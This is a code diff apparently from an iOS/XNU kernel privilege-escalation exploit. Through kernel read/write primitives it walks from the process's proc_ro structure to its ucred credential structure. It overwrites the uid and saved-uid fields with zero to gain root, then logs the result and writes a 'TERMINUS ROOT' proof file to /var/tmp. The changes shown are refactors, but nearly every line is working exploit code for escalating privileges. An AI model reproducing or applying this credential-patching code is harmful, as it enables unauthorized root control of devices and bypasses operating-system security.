@@ -2413,24 +2413,24 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
 
             // ---------- uid0 : patch direct du ucred ----------
             if (trampUid0 && ok && dp) {
-                uint64_t proRoRaw = 0, ucredRaw = 0;
-                uint64_t proRo = 0, ucred = 0;
+                uint64_t proRoRaw = 0, ucRaw = 0;
+                uint64_t proRo = 0, uc = 0;
                 KRWStatus rRo = sR(dp + 0x18, &proRoRaw, 8);
                 s42++;
                 if (rRo == KRWStatusOK) proRo = dec39(proRoRaw);
 
-                KRWStatus rCr = KRWStatusError;
+                int rCr = -1;
                 if (safe(proRo)) {
-                    rCr = sR(proRo + 0x30, &ucredRaw, 8);
+                    rCr = sR(proRo + 0x30, &ucRaw, 8);
                     s42++;
-                    if (rCr == KRWStatusOK) ucred = dec39(ucredRaw);
+                    if (rCr == KRWStatusOK) uc = dec39(ucRaw);
                 }
 
                 uint64_t uidPair = 0xDEADBEEFDEADBEEF;
                 uint64_t svPair = 0xDEADBEEFDEADBEEF;
-                if (safe(ucred)) {
-                    sR(ucred + 0x18, &uidPair, 8); s42++;
-                    sR(ucred + 0x20, &svPair, 8);  s42++;
+                if (safe(uc)) {
+                    sR(uc + 0x18, &uidPair, 8); s42++;
+                    sR(uc + 0x20, &svPair, 8);  s42++;
                 }
                 uint32_t curUid  = (uint32_t)(uidPair & 0xFFFFFFFF);
                 uint32_t curRuid = (uint32_t)(uidPair >> 32);
@@ -2439,18 +2439,18 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 [self writeRunLog:[NSString stringWithFormat:
                     @"S42_UID0_AVANT proc_ro=%#llx ucred=%#llx "
                     @"uid=%u ruid=%u svuid=%u ops=%d",
-                    proRo, ucred, curUid, curRuid, curSvuid, s42]];
+                    proRo, uc, curUid, curRuid, curSvuid, s42]];
 
-                KRWStatus w1 = KRWStatusError, w2 = KRWStatusError;
-                if (safe(ucred)) {
-                    w1 = sW(ucred + 0x18, 0); s42++;
+                int w1 = -1, w2 = -1;
+                if (safe(uc)) {
+                    w1 = sW(uc + 0x18, 0); s42++;
                     uint32_t svKeep = (uint32_t)(svPair >> 32);
                     uint64_t svNew  = (uint64_t)svKeep << 32;
-                    w2 = sW(ucred + 0x20, svNew); s42++;
+                    w2 = sW(uc + 0x20, svNew); s42++;
                 }
 
                 uint64_t chk = 0xDEADBEEF;
-                if (safe(ucred)) { sR(ucred + 0x18, &chk, 8); s42++; }
+                if (safe(uc)) { sR(uc + 0x18, &chk, 8); s42++; }
 
                 uid_t nowUid  = getuid();
                 uid_t nowEuid = geteuid();
@@ -2461,12 +2461,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     w1, w2, chk, nowUid, nowEuid, s42]];
 
                 if (nowUid == 0 || nowEuid == 0) {
-                    int fd = open("/var/tmp/T_uid0", O_WRONLY|O_CREAT|O_TRUNC, 0644);
+                    int fd = open("/var/tmp/T_uid0",
+                                  O_WRONLY|O_CREAT|O_TRUNC, 0644);
                     if (fd >= 0) {
-                        NSString *proof = [NSString stringWithFormat:
-                            @"=== TERMINUS ROOT ===\nuid=%d euid=%d pid=%d\n",
-                            nowUid, nowEuid, getpid()];
-                        write(fd, proof.UTF8String, strlen(proof.UTF8String));
+                        char buf[128];
+                        int n = snprintf(buf, sizeof(buf),
+                            "=== TERMINUS ROOT ===\nuid=%d euid=%d pid=%d\n",
+                            nowUid, nowEuid, getpid());
+                        if (n > 0) write(fd, buf, (size_t)n);
                         close(fd);
                     }
                     int proofOk = access("/var/tmp/T_uid0", F_OK) == 0;
